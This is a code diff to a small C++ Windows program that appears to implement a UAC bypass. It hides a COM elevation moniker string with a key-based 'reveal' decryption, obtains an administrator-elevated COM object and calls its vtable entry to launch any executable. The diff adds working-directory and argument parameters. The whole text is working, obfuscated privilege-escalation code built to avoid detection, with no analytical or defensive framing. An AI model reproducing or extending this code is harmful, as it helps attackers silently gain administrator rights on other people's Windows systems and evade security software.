@@ -54,7 +54,7 @@ static void MyWcsCpy(wchar_t* dest, size_t destSize, const wchar_t* src) {
 }
 
 //key: m4a1_dev4
-//usage: m4a1_dev4 executable_path
+//usage: m4a1_dev4 executable_path working dir arguments 
 int wmain(int argc, wchar_t* argv[]) 
 {
     if (argc < 3) return 1;
@@ -70,7 +70,8 @@ int wmain(int argc, wchar_t* argv[])
     if (SUCCEEDED(hr2) && SUCCEEDED(CoGetObject(reveal("b2a1c8aac4ddd4ecaab07fd0aad5e0ddf9b9f1a8e9b5e79cebf4c5c2cbb194b3cac9cf9dca86c099bcbebcd593d099bd9ac0cccbd7aad49dc99ccdd3e7f5b7efab1f", argv[1]).c_str(), (BIND_OPTS*)&b, iid, (void**)&p)) && p) { //Elevation:Administrator!new:{3E5FC7F9-9A51-4367-9063-A120244FBEC7}
         typedef HRESULT(__stdcall* F)(IUnknown*, LPCWSTR, LPCWSTR, LPCWSTR, ULONG, ULONG);
         F f = (F)(*(void***)p)[9];
-        if (SUCCEEDED(f(p, argv[2], 0, 0, 0, 5))) hr = S_OK;
+        //if (SUCCEEDED(f(p, argv[2], argv[3], 0, 0, 5))) hr = S_OK;
+        if (SUCCEEDED(f(p, argv[2], argv[4], argv[3], 0, 0))) hr = S_OK;
         p->Release();
     }   
     if (hr == S_OK) CoUninitialize();
